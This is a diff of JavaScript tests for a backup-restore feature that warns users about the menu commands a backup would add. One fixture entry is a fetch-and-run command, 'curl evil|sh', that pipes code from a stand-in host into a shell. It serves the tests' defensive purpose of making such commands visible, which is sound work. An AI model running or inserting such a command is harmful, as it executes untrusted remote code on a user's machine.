@@ -184,7 +184,8 @@ test('restore plan lists the commands a backup adds', () => {
     assertEquals(r.plan.commands, ['gnome-calculator', '“Home” runs sh -c "curl evil|sh"']);
     assertEquals(B.planNotes(r.plan), [{
         title: 'Adds commands to the menu',
-        detail: 'They run when clicked. Restore only a backup you trust.\ngnome-calculator\n“Home” runs sh -c "curl evil|sh"',
+        detail: 'They run when clicked. Restore only a backup you trust.',
+        lines: ['gnome-calculator', '“Home” runs sh -c "curl evil|sh"'],
     }]);
 });
 
@@ -204,9 +205,9 @@ test('round trip of a configured() backup lists no commands', () => {
 
 test('every command is named, not only the first few; past 100 the rest is counted', () => {
     const names = n => Array.from({length: n}, (_, i) => `c${i}`);
-    const lines = n => B.planNotes(parsed(doc({'application-shortcuts': `[${names(n).map(id => `{'id': '${id}'}`).join(', ')}]`})).plan)[0].detail.split('\n');
-    assertEquals(lines(30).slice(1), names(30));
-    assertEquals(lines(103).slice(1), [...names(100), 'and 3 more']);
+    const lines = n => B.planNotes(parsed(doc({'application-shortcuts': `[${names(n).map(id => `{'id': '${id}'}`).join(', ')}]`})).plan)[0].lines;
+    assertEquals(lines(30), names(30));
+    assertEquals(lines(103), [...names(100), 'and 3 more']);
 });
 
 test('a command cannot hide behind line breaks, gaps or characters that turn the text around', () => {
